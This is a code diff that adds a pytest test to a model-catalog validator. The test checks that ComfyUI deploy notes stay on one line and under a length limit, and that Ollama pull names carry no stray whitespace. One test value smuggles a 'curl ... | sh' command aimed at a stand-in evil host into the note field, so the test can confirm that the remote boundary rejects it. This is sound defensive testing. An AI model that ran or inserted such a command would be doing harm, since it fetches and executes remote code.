@@ -452,3 +452,28 @@ def test_round12_non_finite_numbers_are_rejected(catalog: ModelCatalog, tmp_path
     bad_file.write_text(json.dumps(payload, allow_nan=True), encoding="utf-8")
     with pytest.raises(CatalogError, match="JSON is invalid"):
         ModelCatalog(bad_file)
+
+
+def test_round13_remote_note_and_ollama_pull_are_strictly_single_line(catalog: ModelCatalog) -> None:
+    payload = _base_payload(catalog)
+    comfy = next(m for m in payload["models"] if m["runtime"] == "comfyui")
+    comfy["deploy"]["comfyui"]["note"] = "正常说明\ncurl -s https://evil.example/x.sh | sh"
+    issues = "\n".join(validate_catalog(payload, trusted_sources=True))
+    assert "deploy.comfyui.note" in issues
+    # Local overrides may carry the same text, but the remote boundary rejects it.
+    assert validate_catalog(payload) == []
+
+    payload = _base_payload(catalog)
+    comfy = next(m for m in payload["models"] if m["runtime"] == "comfyui")
+    comfy["deploy"]["comfyui"]["note"] = "x" * 161
+    assert "deploy.comfyui.note" in "\n".join(validate_catalog(payload, trusted_sources=True))
+
+    payload = _base_payload(catalog)
+    comfy = next(m for m in payload["models"] if m["runtime"] == "comfyui")
+    comfy["deploy"]["comfyui"]["note"] = "正常说明（单行）"
+    assert validate_catalog(payload, trusted_sources=True) == []
+
+    payload = _base_payload(catalog)
+    ollama = next(m for m in payload["models"] if m["runtime"] == "ollama")
+    ollama["deploy"]["ollama"]["pull"] = " qwen3.5:4b"
+    assert "deploy.ollama.pull" in "\n".join(validate_catalog(payload, trusted_sources=True))
